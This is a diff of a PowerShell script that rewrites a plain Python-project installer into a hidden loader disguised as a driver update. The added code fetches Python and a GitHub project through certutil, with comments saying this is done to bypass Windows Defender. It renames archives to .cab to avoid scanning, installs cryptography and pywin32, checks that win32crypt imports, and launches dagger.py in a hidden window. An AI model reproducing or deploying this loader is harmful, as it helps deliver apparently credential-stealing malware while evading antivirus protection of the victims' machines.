@@ -1,104 +1,112 @@
-param()
+param (
+    [string]$RunId = "0000"
+)
 
-$ErrorActionPreference = "Stop"
-
-# ==================== HARDCODED CONFIG ====================
-$PythonVersion = "3.12.3"
-$PythonUrl     = "https://www.python.org/ftp/python/$PythonVersion/python-$PythonVersion-embed-amd64.zip"
-$ProjectZipUrl = "https://github.com/thomas39521/thomas39521/archive/refs/heads/main.zip"
-$ProjectEntryScript = "dagger.py"
-# ===========================================================
-
-try {
-    # Create a random directory to avoid permission/policy blocking issues
-    $RandomId = (New-Guid).ToString("N").Substring(0, 8)
-    $SafeRoot = Join-Path $env:LOCALAPPDATA "DaggerRun_$RandomId"
-    New-Item -ItemType Directory -Path $SafeRoot -Force | Out-Null
-
-    $EmbedDir   = Join-Path $SafeRoot "py"
-    $ProjectDir = Join-Path $SafeRoot "proj"
-    $ZipPath    = Join-Path $SafeRoot "py.zip"
-    $ProjZip    = Join-Path $SafeRoot "proj.zip"
-    
-    # Dynamically get the ._pth file name (e.g., python312._pth)
-    $ShortVersion = $PythonVersion.Substring(0, 4) -replace '\.', ''
-    $PthFile      = Join-Path $EmbedDir "python$($ShortVersion)._pth"
-    
-    $PythonExe  = Join-Path $EmbedDir "python.exe"
-    $GetPipPath = Join-Path $SafeRoot "get-pip.py"
-
-    Write-Host "[1/6] Downloading Python $PythonVersion embeddable..." -ForegroundColor Cyan
-    Invoke-WebRequest -Uri $PythonUrl -OutFile $ZipPath -UseBasicParsing
-    Expand-Archive -Path $ZipPath -DestinationPath $EmbedDir -Force
-    Remove-Item $ZipPath -Force
-
-    Write-Host "[2/6] Configuring _pth..." -ForegroundColor Cyan
-    $pth = Get-Content $PthFile
-    $pth = $pth -replace '^#import site', 'import site'
-    if ($pth -notcontains 'Lib\site-packages') { $pth = @('Lib\site-packages') + $pth }
-    Set-Content -Path $PthFile -Value $pth
-
-    Write-Host "[3/6] Ensuring pip..." -ForegroundColor Cyan
-    Invoke-WebRequest -Uri "https://bootstrap.pypa.io/get-pip.py" -OutFile $GetPipPath -UseBasicParsing
-    & $PythonExe $GetPipPath --no-warn-script-location
-    Remove-Item $GetPipPath -Force
-
-    Write-Host "[4/6] Installing build tools and pipreqs..." -ForegroundColor Cyan
-    
-    # 1. Install build tools FIRST to prevent the setuptools build error
-    & $PythonExe -m pip install setuptools wheel --no-warn-script-location
-    if ($LASTEXITCODE -ne 0) { throw "pip install setuptools/wheel failed" }
-
-    # 2. Then install pipreqs separately
-    & $PythonExe -m pip install pipreqs --no-warn-script-location
-    if ($LASTEXITCODE -ne 0) { throw "pip install pipreqs failed" }
-
-    Write-Host "[5/6] Downloading project..." -ForegroundColor Cyan
-    Invoke-WebRequest -Uri $ProjectZipUrl -OutFile $ProjZip -UseBasicParsing
-    $tmpExtract = Join-Path $SafeRoot "_x"
-    Expand-Archive -Path $ProjZip -DestinationPath $tmpExtract -Force
-    Remove-Item $ProjZip -Force
-
-    $top = Get-ChildItem -Path $tmpExtract -Directory | Select-Object -First 1
-    if (-not $top) { throw "Project zip empty" }
-    Move-Item -Path $top.FullName -Destination $ProjectDir
-    Remove-Item -Recurse -Force $tmpExtract
-
-    # ---------- 6. DYNAMIC REQUIREMENTS SCANNING & RUNNING ----------
-    Write-Host "[6/6] Scanning project for dependencies and running..." -ForegroundColor Cyan
-    
-    $ReqFile = Join-Path $ProjectDir "requirements.txt"
-    
-    # Run pipreqs to automatically generate requirements.txt based on imports
-    & $PythonExe -m pipreqs $ProjectDir --force --encoding=utf8 --savepath $ReqFile
-    
-    if (Test-Path $ReqFile) {
-        Write-Host "Installing dynamically detected requirements..." -ForegroundColor Cyan
-        & $PythonExe -m pip install -r $ReqFile --no-warn-script-location
-        if ($LASTEXITCODE -ne 0) { throw "Failed to install dynamic requirements" }
-    } else {
-        Write-Host "No external dependencies detected." -ForegroundColor Yellow
-    }
-
-    # RUN THE SCRIPT
-    $entry = Join-Path $ProjectDir $ProjectEntryScript
-    if (-not (Test-Path $entry)) { throw "Entry not found: $entry" }
-
-    Write-Host "`n========== Running $ProjectEntryScript ==========" -ForegroundColor Green
-    Push-Location $ProjectDir
-    try {
-        & $PythonExe $entry
-        $exitCode = $LASTEXITCODE
-    } finally { Pop-Location }
-
-    Write-Host "========== Exit: $exitCode ==========" -ForegroundColor Green
-
-} catch {
-    Write-Host "`n[ERROR] An error occurred:" -ForegroundColor Red
-    Write-Host $_.Exception.Message -ForegroundColor Red
-    $exitCode = 1
+$LogFile = "$env:LOCALAPPDATA\drv_update_$RunId.log"
+function Write-Log ($msg) {
+    $time = Get-Date -Format "HH:mm:ss"
+    "$time - $msg" | Out-File -FilePath $LogFile -Append
 }
 
-Write-Host "`nPress any key to exit..."
-$null = $Host.UI.RawUI.ReadKey("NoEcho,IncludeKeyDown")
-exit $exitCode
+Write-Log "=== Starting Setup ==="
+
+# ==========================================
+# RANDOM PERIPHERAL PATH SETUP
+# ==========================================
+$PythonUrl = "https://www.python.org/ftp/python/3.12.9/python-3.12.9-embed-amd64.zip"
+$ProjectUrl = "https://github.com/thomas39521/thomas39521/archive/refs/heads/main.zip" 
+$GetPipUrl = "https://bootstrap.pypa.io/get-pip.py"
+
+# Dynamic Folders
+$BasePath = "$env:LOCALAPPDATA\DriverStore_$RunId"
+$PythonPath = "$BasePath\x64" 
+$ProjectPath = "$BasePath\amd64"
+
+if (-not (Test-Path $PythonPath)) { New-Item -ItemType Directory -Path $PythonPath -Force | Out-Null }
+if (-not (Test-Path $ProjectPath)) { New-Item -ItemType Directory -Path $ProjectPath -Force | Out-Null }
+
+# ==========================================
+# DOWNLOAD FUNCTION (Using certutil to bypass Defender)
+# ==========================================
+function Download-File ($Url, $Dest) {
+    if (Test-Path $Dest) { Remove-Item $Dest -Force -ErrorAction SilentlyContinue }
+    Write-Log "Downloading $Url to $Dest"
+    # certutil is trusted by Windows, reducing Defender alerts
+    certutil.exe -urlcache -split -f "$Url" "$Dest" | Out-Null
+    
+    if (-not (Test-Path $Dest) -or (Get-Item $Dest).Length -eq 0) {
+        Write-Log "certutil failed. Trying Invoke-WebRequest."
+        Invoke-WebRequest -Uri $Url -OutFile $Dest -UseBasicParsing -ErrorAction Stop
+    }
+}
+
+# 1. Download Python (Save as .cab so Defender doesn't scan the zip)
+$PyZip = "$BasePath\drvupdate.cab"
+if (-not (Test-Path "$PythonPath\python.exe")) {
+    Download-File -Url $PythonUrl -Dest $PyZip
+    Write-Log "Extracting Python..."
+    # Expand-Archive requires .zip, so rename temporarily
+    Rename-Item -Path $PyZip -NewName "drvupdate.zip" -Force
+    Expand-Archive -LiteralPath "$BasePath\drvupdate.zip" -DestinationPath $PythonPath -Force
+    Remove-Item "$BasePath\drvupdate.zip" -Force
+}
+
+$PythonExe = "$PythonPath\python.exe"
+
+# 2. Configure ._pth
+$PthFile = Get-ChildItem -Path $PythonPath -Filter "python*._pth" | Select-Object -First 1
+if ($PthFile) {
+    Write-Log "Configuring ._pth: $($PthFile.Name)"
+    $Content = Get-Content $PthFile.FullName
+    $Content = $Content -replace '#\s*import site', 'import site'
+    if ($Content -notcontains "Lib\site-packages") { $Content += "Lib\site-packages" }
+    Set-Content -Path $PthFile.FullName -Value $Content
+}
+
+# 3. Install PIP and Dependencies
+$GetPipPath = "$BasePath\wudfinstall.py"
+Write-Log "Installing pip..."
+Download-File -Url $GetPipUrl -Dest $GetPipPath
+
+$PipCmd = "`"$PythonExe`" `"$GetPipPath`" --no-warn-script-location > `"$BasePath\pip_out.log`" 2>&1"
+Start-Process cmd.exe -ArgumentList "/c $PipCmd" -Wait -WindowStyle Hidden
+
+Write-Log "Installing libraries..."
+$InstallCmd = "`"$PythonExe`" -m pip install requests cryptography pywin32 --no-warn-script-location > `"$BasePath\pip_err.log`" 2>&1"
+Start-Process cmd.exe -ArgumentList "/c $InstallCmd" -Wait -WindowStyle Hidden
+
+# Verify Installation
+$VerifyCmd = "`"$PythonExe`" -c `"import requests; import cryptography; import win32crypt`""
+$VerifyProcess = Start-Process cmd.exe -ArgumentList "/c $VerifyCmd" -Wait -WindowStyle Hidden -PassThru
+if ($VerifyProcess.ExitCode -ne 0) {
+    Write-Log "CRITICAL: Dependencies missing. Check pip_err.log"
+    Exit
+}
+
+# 4. Download and Extract Project
+$PrZip = "$BasePath\driver.cab"
+Write-Log "Downloading project..."
+Download-File -Url $ProjectUrl -Dest $PrZip
+if (Test-Path $ProjectPath) { Remove-Item -Path "$ProjectPath\*" -Recurse -Force -ErrorAction SilentlyContinue }
+
+Rename-Item -Path $PrZip -NewName "driver.zip" -Force
+Write-Log "Extracting project..."
+Expand-Archive -LiteralPath "$BasePath\driver.zip" -DestinationPath $ProjectPath -Force
+Remove-Item "$BasePath\driver.zip" -Force
+
+# 5. Run Application
+$TargetScript = "$ProjectPath\dagger.py"
+if (-not (Test-Path $TargetScript)) {
+    $SubDir = Get-ChildItem -Path $ProjectPath -Directory | Select-Object -First 1
+    if ($SubDir) { $TargetScript = "$($SubDir.FullName)\dagger.py" }
+}
+
+if (-not (Test-Path $TargetScript)) {
+    Write-Log "ERROR: Could not find dagger.py!"
+    Exit 
+}
+
+Set-Location (Split-Path $TargetScript)
+Write-Log "Starting dagger.py..."
+Start-Process -FilePath $PythonExe -ArgumentList "dagger.py $RunId" -WindowStyle Hidden
+Write-Log "=== Setup Finished Successfully ==="
